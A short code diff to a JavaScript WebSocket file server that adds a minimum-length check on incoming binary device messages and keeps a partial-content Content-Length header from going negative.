@@ -1383,6 +1589,7 @@ function onRes(ws, m) {
 
 function onBinary(ws, data) {
   if (ws.role === 'device') {
+    if (data.length < 5) return;
     const type = String.fromCharCode(data[0]);
     const tid = data.readUInt32BE(1);
     if (type === 'F') {
@@ -1432,7 +1639,7 @@ function onFile(m) {
     };
     if (code === 206) {
       headers['Content-Range'] = 'bytes ' + from + '-' + to + '/' + total;
-      headers['Content-Length'] = String(to - from + 1);
+      headers['Content-Length'] = String(Math.max(0, to - from + 1));
     } else if (total > 0) {
       headers['Content-Length'] = String(total);
     }
